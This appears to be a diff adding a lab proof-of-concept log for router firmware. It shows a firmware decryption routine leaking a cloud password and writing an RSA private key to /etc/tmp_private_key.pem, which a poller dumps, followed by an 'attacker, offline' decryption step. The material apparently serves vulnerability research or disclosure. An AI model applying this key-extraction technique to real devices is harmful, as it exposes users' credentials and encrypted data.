@@ -1,0 +1,30 @@
+=== LAB PoC start; uptime76.82 33.29; /tmp/dut_bootdone (firmware end-of-boot marker): present ===
+--- TCP/UDP listeners (firmware netstat):
+tcp        0      0 127.0.0.1:20003         0.0.0.0:*               LISTEN      7924/uhttpd
+tcp        0      0 127.0.0.1:20002         0.0.0.0:*               LISTEN      3869/tmpsvr
+tcp        0      0 0.0.0.0:443             0.0.0.0:*               LISTEN      6132/uhttpd
+tcp        0      0 0.0.0.0:80              0.0.0.0:*               LISTEN      6132/uhttpd
+tcp        0      0 :::443                  :::*                    LISTEN      6132/uhttpd
+tcp        0      0 :::80                   :::*                    LISTEN      6132/uhttpd
+udp        0      0 0.0.0.0:20002           0.0.0.0:*                           3869/tmpsvr
+--- uhttpd pid 7924; cwd=/; cmd: /usr/sbin/uhttpd -f -p 127.0.0.1:20003 -D -h /var/firmwares 
+--- HTTP dispatcher on plain TCP/80 from inside the guest:
+wget: server returned error: HTTP/1.1 403 Forbidden
+
+=== LAB PoC 1: device-side decryption with firmware tools only (cwd=/, as for uhttpd) ===
+before the call: ls: /etc/tmp_private_key.pem: No such file or directory
+tmp_handle_string() returned      : TGFiLURlY28tQ2xvdWQtUHcjMjAyNA==
+returned value, base64-decoded    : Lab-Deco-Cloud-Pw#2024
+after the call : -rw-r--r--    1 root     root             0 Dec 28 13:46 /etc/tmp_private_key.pem
+--- key material the module wrote to /etc/tmp_private_key.pem while decrypting (dumped by a 50 ms poller):
+-----BEGIN RSA PRIVATE KEY-----
+MIIEpAIBAAKCAQEAwl9IoJBfkDjORrwnFkE8+gykYmjyOU9XjLaglwX0kDvSsGWk
+[... 27 lines in total ...]
+-----END RSA PRIVATE KEY-----
+sha256 of the runtime key file: 8b1ea6a396f594b5656e059a289e9183b915ec9787099268679f3e5237aabd21
+--- firmware openssl on the dumped runtime key: OpenSSL 1.0.2d 9 Jul 2015
+RSA key ok
+=== LAB PoC 2: attacker, offline: firmware openssl + the extracted key ===
+ciphertext blob: 256 bytes; plaintext:
+Lab-Deco-Cloud-Pw#2024
+=== LAB PoC done ===
